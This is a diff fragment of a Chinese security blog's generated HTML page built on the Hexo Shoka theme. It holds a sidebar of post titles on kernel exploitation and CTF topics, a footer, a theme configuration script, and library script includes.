+    <span><a href="/2026/02/09/chunk-extend-overlapping/" title="Chunk Extend and Overlapping">Chunk Extend and Overlapping</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+<a href="/categories/Paper/" title="分类于 Paper">Paper</a>
+</div>
+
+    <span><a href="/2026/01/24/RefleXGenThe_unexamined_code_is_not_worth_using/" title="【论文笔记】RefleXGen：The unexamined code is not worth using">【论文笔记】RefleXGen：The unexamined code is not worth using</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+<a href="/categories/%E5%86%85%E6%A0%B8%E5%AE%89%E5%85%A8%E4%BF%AE%E7%82%BC/" title="分类于 内核安全修炼">内核安全修炼</a>
+</div>
+
+    <span><a href="/2026/04/18/kernel-env/" title="Linux Kernel Pwn：Environment Build - Kernel Compilation and Create a Loadable Kernel Module">Linux Kernel Pwn：Environment Build - Kernel Compilation and Create a Loadable Kernel Module</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+</div>
+
+    <span><a href="/2025/02/14/hello-world/" title="Hello World">Hello World</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+<a href="/categories/%E5%86%85%E6%A0%B8%E5%AE%89%E5%85%A8%E4%BF%AE%E7%82%BC/" title="分类于 内核安全修炼">内核安全修炼</a>
+</div>
+
+    <span><a href="/2026/05/05/kpti-bypass/" title="Linux Kernel Pwn：Kernel ROP with KPTI bypass">Linux Kernel Pwn：Kernel ROP with KPTI bypass</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+<a href="/categories/Agent/" title="分类于 Agent">Agent</a>
+</div>
+
+    <span><a href="/2026/12/07/thinking-of-datacon-2026-apt-log-analysis/" title="记参加DataCon大数据安全竞赛2026-APT日志分析智能体开发赛道">记参加DataCon大数据安全竞赛2026-APT日志分析智能体开发赛道</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+<a href="/categories/%E6%B8%97%E9%80%8F%E5%AE%9E%E5%BD%95/" title="分类于 渗透实录">渗透实录</a>
+</div>
+
+    <span><a href="/2026/11/19/a-test-I-did-on-some-malware-disguised-as-adult-software/" title="记一次对某伪装成色情软件的恶意软件测试">记一次对某伪装成色情软件的恶意软件测试</a></span>
+  </li>
+
+      
+  <li class="item">
+    
+<div class="breadcrumb">
+<a href="/categories/fmtstr/" title="分类于 fmtstr">fmtstr</a>
+</div>
+
+    <span><a href="/2026/01/23/fmtstr-exploit-x64/" title="fmtstr exploit in x64">fmtstr exploit in x64</a></span>
+  </li>
+
+  </ul>
+</div>
+<div>
+  <h2>最新评论</h2>
+  <ul class="leancloud-recent-comment"></ul>
+</div>
+
+        </div>
+        <div class="status">
+  <div class="copyright">
+    
+    &copy; 2025 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="ic i-sakura rotate"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">Rainie @ Rainie的碎碎念</span>
+  </div>
+  <div class="powered-by">
+    基于 <span class="exturl" data-url="aHR0cHM6Ly9oZXhvLmlv">Hexo</span> & Theme.<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL2FtZWhpbWUvaGV4by10aGVtZS1zaG9rYQ==">Shoka</span>
+  </div>
+</div>
+
+      </div>
+    </footer>
+  </div>
+<script data-config type="text/javascript">
+  var LOCAL = {
+    path: '2026/02/20/use-after-free-learning/',
+    favicon: {
+      show: "（●´3｀●）やれやれだぜ",
+      hide: "(´Д｀)大変だ！"
+    },
+    search : {
+      placeholder: "文章搜索",
+      empty: "关于 「 ${query} 」，什么也没搜到",
+      stats: "${time} ms 内找到 ${hits} 条结果"
+    },
+    valine: true,fancybox: true,
+    copyright: '复制成功，转载请遵守 <i class="ic i-creative-commons"></i>BY-NC-SA 协议。',
+    ignores : [
+      function(uri) {
+        return uri.includes('#');
+      },
+      function(uri) {
+        return new RegExp(LOCAL.path+"$").test(uri);
+      }
+    ]
+  };
+</script>
+
+<script src="https://cdn.polyfill.io/v2/polyfill.js"></script>
+
+<script src="//cdn.jsdelivr.net/combine/npm/pace-js@1.0.2/pace.min.js,npm/pjax@0.2.8/pjax.min.js,npm/whatwg-fetch@3.4.0/dist/fetch.umd.min.js,npm/animejs@3.2.0/lib/anime.min.js,npm/algoliasearch@4/dist/algoliasearch-lite.umd.js,npm/instantsearch.js@4/dist/instantsearch.production.min.js,npm/lozad@1/dist/lozad.min.js,npm/quicklink@2/dist/quicklink.umd.js"></script>
+
+<script src="/js/app.js?v=0.2.5"></script>
 
 
 
 
-  
-<script src="/js/love.js"></script>
-<script src="/js/sakura.js"></script>
-
-
-
-<!-- 主题的启动项，将它保持在最底部 -->
-<!-- the boot of the theme, keep it at the bottom -->
-<script  src="/js/boot.js" ></script>
-
-
-  
-
-  <noscript>
-    <div class="noscript-warning">博客在允许 JavaScript 运行的环境下浏览效果更佳</div>
-  </noscript>
 </body>
 </html>
